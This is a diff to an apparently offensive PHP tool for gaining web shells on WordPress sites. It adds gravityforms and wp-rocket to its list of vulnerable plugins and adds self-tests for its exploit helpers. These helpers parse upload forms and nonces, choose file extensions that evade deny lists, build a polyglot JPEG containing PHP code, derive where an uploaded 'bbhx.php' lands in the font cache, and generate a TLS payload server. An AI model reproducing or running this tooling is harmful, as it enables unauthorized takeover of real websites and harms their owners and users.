@@ -181,7 +181,7 @@ function cmd_shell(Http $h, array $opts) {
     $shell = acquire_shell($h, $opts, $recon);
     if (!$shell) {
         bad('shell belum dapat');
-        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads / activitypub / acf-extended / the-events-calendar) ATAU kredensial (-U/-P)');
+        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads / activitypub / gravityforms / wp-rocket / acf-extended / the-events-calendar) ATAU kredensial (-U/-P)');
         record('shell', null);
         exit(1);
     }
@@ -304,6 +304,8 @@ function cmd_selftest() {
         'acf-extended'     => ['version' => '0.9.1.1'],
         'the-events-calendar' => ['version' => '6.17.3'],
         'activitypub'      => ['version' => '9.4.3'],
+        'gravityforms'     => ['version' => '3.2.1'],
+        'wp-rocket'        => ['version' => '3.24.1'],
     ], null);
     $notHit = array_diff($dbSlugs, array_column($hits, 'slug'));
     ($missing || $notHit) ? bad('vuln_db/probe: missing=' . implode(',', $missing) . ' nothit=' . implode(',', $notHit))
@@ -442,6 +444,96 @@ function cmd_selftest() {
     (($okApPoly && $rc4 === 0 && $okApUrl && $okApImg)
         ? ok('activitypub payload/router OK (polyglot RIFF+PHP, router lint bersih, URL cache md5(path), parse img emoji)')
         : bad('activitypub helpers: poly=' . var_export($okApPoly, true) . ' lint=' . $rc4 . ' url=' . var_export($okApUrl, true) . ' img=' . var_export($okApImg, true)));
+    // 10g) gravityforms: matching versi + state hash + parse form + filter rung + parse respons async
+    $gfHits = array_column(vuln_hits(['gravityforms' => ['version' => '3.2.1']], null), 'slug');
+    $gfSafe = vuln_hits(['gravityforms' => ['version' => '3.2.2']], null);
+    $gfSafe2 = vuln_hits(['gravityforms' => ['version' => '3.3.0']], null);
+    (in_array('gravityforms', $gfHits) && empty($gfSafe) && empty($gfSafe2))
+        ? ok('vuln: gravityforms 3.2.1 kena, 3.2.2/3.3.0 tidak (hardening gate)')
+        : bad('vuln: gravityforms matching versi salah');
+    $gfStateJson = json_encode(['form_id' => '7d991c557974487d4a9e6994dac13eec', 'url' => ['aaa', 'bbb'], 'form_id2' => 'x']);
+    $gfState = base64_encode(json_encode([$gfStateJson, 'sig123', 1798728597]));
+    (gf_state_hash($gfState) === '7d991c557974487d4a9e6994dac13eec' && gf_state_hash('') === '' && gf_state_hash('!!!') === '')
+        ? ok('gf_state_hash OK (base64 JSON -> hash direktori form)')
+        : bad('gf_state_hash: ' . var_export(gf_state_hash($gfState), true));
+    $gfHtml = "<form method='post' enctype='multipart/form-data' id='gform_1' action='/?page_id=17' data-formid='1' novalidate>"
+        . "<input type='hidden' name='state_1' value='" . $gfState . "' />"
+        . "<input name='input_1' id='input_1_1' type='file' class='' />"
+        . "<input name='input_2' id='input_1_2' type='text' value='' aria-required=\"true\" />"
+        . "<span class='gform_fileupload_rules'>Accepted file types: jpg, Max. file size: 40 MB.</span>"
+        . "<input type='submit' name='gform_submit' value='1' /></form>";
+    $gfc = gf_parse_forms($gfHtml, 'http://x/?page_id=17');
+    $okGfParse = count($gfc) === 1
+        && ($gfc[0]['form_id'] ?? '') === '1'
+        && ($gfc[0]['field_id'] ?? 0) === 1
+        && ($gfc[0]['action'] ?? '') === 'http://x/?page_id=17'
+        && ($gfc[0]['values']['input_2'] ?? '') === 'bbhx'
+        && ($gfc[0]['dir_hash'] ?? '') === '7d991c557974487d4a9e6994dac13eec'
+        && ($gfc[0]['rules_allowed'] ?? []) === ['jpg']
+        && ($gfc[0]['settings'] ?? null) === null;
+    $okGfParse ? ok('gf_parse_forms OK (form_id, field file, action absolut, dummy required, state hash, rules jpg)')
+        : bad('gf_parse_forms: ' . json_encode($gfc));
+    $gfState2 = base64_encode(json_encode([json_encode(['form_id' => 'aaaabbbbccccdddd']), 'sig', 1]));
+    $gfHtml2 = "<form method='post' id='gform_2' action='http://x/f' data-formid='2' novalidate>"
+        . "<div id='gform_multifile_upload_2_3' data-settings='" . htmlspecialchars(json_encode([
+            'url' => 'http://x/?gf_page=slug',
+            'file_data_name' => 'file',
+            'multipart_params' => ['form_id' => 2, 'field_id' => 3, '_gform_file_upload_nonce_2_3' => 'nn11'],
+            'filters' => ['mime_types' => [['extensions' => '*']]],
+            'gf_vars' => ['disallowed_extensions' => ['php']],
+        ]), ENT_QUOTES) . "' class='gform_fileupload_multifile'></div>"
+        . "<input type='hidden' name='state_2' value='" . $gfState2 . "' /></form>";
+    $gfc3 = gf_parse_forms($gfHtml2, 'http://x/f');
+    $okGfMf = count($gfc3) === 1
+        && ($gfc3[0]['form_id'] ?? '') === '2'
+        && ($gfc3[0]['field_id'] ?? 0) === 3
+        && ($gfc3[0]['dir_hash'] ?? '') === 'aaaabbbbccccdddd'
+        && (($gfc3[0]['settings']['url'] ?? '') === 'http://x/?gf_page=slug')
+        && (($gfc3[0]['settings']['multipart_params']['_gform_file_upload_nonce_2_3'] ?? '') === 'nn11');
+    $okGfMf ? ok('gf_parse_forms multifile OK (div plupload -> field_id 3, settings url+nonce, state hash)')
+        : bad('gf_parse_forms multifile: ' . json_encode($gfc3));
+    $gfRungs = gf_filter_rungs(gf_rungs(), $gfc[0]);
+    $okGfRung = count($gfRungs) === 1 && ($gfRungs[0]['ext'] ?? '') === 'jpg';
+    $gfSettings = ['url' => 'http://x/?gf_page=slug', 'multipart_params' => ['form_id' => 1, 'field_id' => 1, '_gform_file_upload_nonce_1_1' => 'n'], 'filters' => ['mime_types' => [['extensions' => '*']]], 'gf_vars' => ['disallowed_extensions' => ['php', 'phtml', 'phar']]];
+    $gfc2 = $gfc[0];
+    $gfc2['settings'] = $gfSettings;
+    $gfc2['rules_allowed'] = null;
+    $gfRungs2 = gf_filter_rungs(gf_rungs(), $gfc2);
+    $exts2 = array_column($gfRungs2, 'ext');
+    $okGfRung2 = !in_array('php', $exts2, true) && !in_array('phtml', $exts2, true) && in_array('jpg', $exts2, true) && in_array('pht', $exts2, true);
+    (($okGfRung && $okGfRung2)
+        ? ok('gf_filter_rungs OK (rules jpg -> 1 rung; data-settings disallowed php/phtml -> hilang, pht tetep)')
+        : bad('gf_filter_rungs: ' . json_encode([$exts2])));
+    $gfAsync = gf_parse_async_resp('{"status":"ok","data":{"temp_filename":"gf_1DnappcOKATtCAb8T13WJYqihzvKXgwJ.jpg","uploaded_filename":"x.jpg"}}');
+    $gfAsyncBad = gf_parse_async_resp('{"status":"error","error":{"code":104,"message":"The uploaded file type is not allowed."}}');
+    $gfPoly = gf_rung_content('jpg');
+    $okGfAsync = ($gfAsync['ok'] ?? false) === true && ($gfAsync['temp'] ?? '') === 'gf_1DnappcOKATtCAb8T13WJYqihzvKXgwJ.jpg'
+        && ($gfAsyncBad['ok'] ?? true) === false
+        && starts_with($gfPoly, "\xFF\xD8") && has($gfPoly, '<?php') && has($gfPoly, 'bbhx');
+    $okGfAsync ? ok('gf async parse + polyglot JPEG OK') : bad('gf async/polyglot: ' . json_encode([$gfAsync, $gfAsyncBad]));
+    // 10h) wp-rocket: matching versi + beacon data parse + hosted link + font URL + lint server TLS
+    $wrHits = array_column(vuln_hits(['wp-rocket' => ['version' => '3.24.1']], null), 'slug');
+    $wrSafe = vuln_hits(['wp-rocket' => ['version' => '3.24.2']], null);
+    (in_array('wp-rocket', $wrHits) && empty($wrSafe))
+        ? ok('vuln: wp-rocket 3.24.1 kena, 3.24.2 tidak (patched)')
+        : bad('vuln: wp-rocket matching versi salah');
+    $bdHtml = '<script>var rocket_beacon_data = {"ajax_url":"http:\/\/x\/wp-admin\/admin-ajax.php","nonce":"2ff36599b3","url":"http:\/\/x","is_mobile":false,"processed_extensions":["woff2","woff","ttf"]};</script>';
+    $bd = wpr_beacon_data($bdHtml);
+    $okBd = is_array($bd) && ($bd['nonce'] ?? '') === '2ff36599b3' && ($bd['url'] ?? '') === 'http://x'
+        && ($bd['processed_extensions'][0] ?? '') === 'woff2'
+        && wpr_beacon_data('<html>gak ada beacon</html>') === null;
+    $okBd ? ok('wpr_beacon_data OK (nonce+url+processed_extensions; tanpa beacon -> null)')
+        : bad('wpr_beacon_data: ' . json_encode($bd));
+    $wrHref = 'http://x/wp-content/cache/fonts/1/google-fonts/css/0/d/f/8f4c77e94ce289ff102778c699db9.css';
+    $linkHtml = '<link crossorigin data-wpr-hosted-gf-parameters="x=//fonts.googleapis.com/css2?family=Pwn.woff2" href="' . $wrHref . '" rel="preload">';
+    $okWrLink = wpr_parse_hosted_link($linkHtml) === $wrHref
+        && wpr_font_url_from_css($wrHref, 'bbhx.php') === 'http://x/wp-content/cache/fonts/1/google-fonts/fonts/bbhx.php';
+    $okWrLink ? ok('wpr hosted-link + font URL derivasi OK') : bad('wpr link/font url: ' . wpr_parse_hosted_link($linkHtml));
+    $wrSrv = wpr_server_script('/tmp/c.pem', '/tmp/k.pem', 'payload.test', 8443);
+    $o5 = []; $rc5 = 1;
+    exec(escapeshellarg(PHP_BINARY) . ' -l ' . escapeshellarg($wrSrv) . ' 2>&1', $o5, $rc5);
+    $rc5 === 0 ? ok('wpr payload server TLS lint OK') : bad('wpr server lint: ' . implode("\n", $o5));
+    @unlink($wrSrv);
     // 11) timing -> nama file (uniqid 13 hex)
     $us = 1798533032530000;
     $hex = pe_us_hex($us);
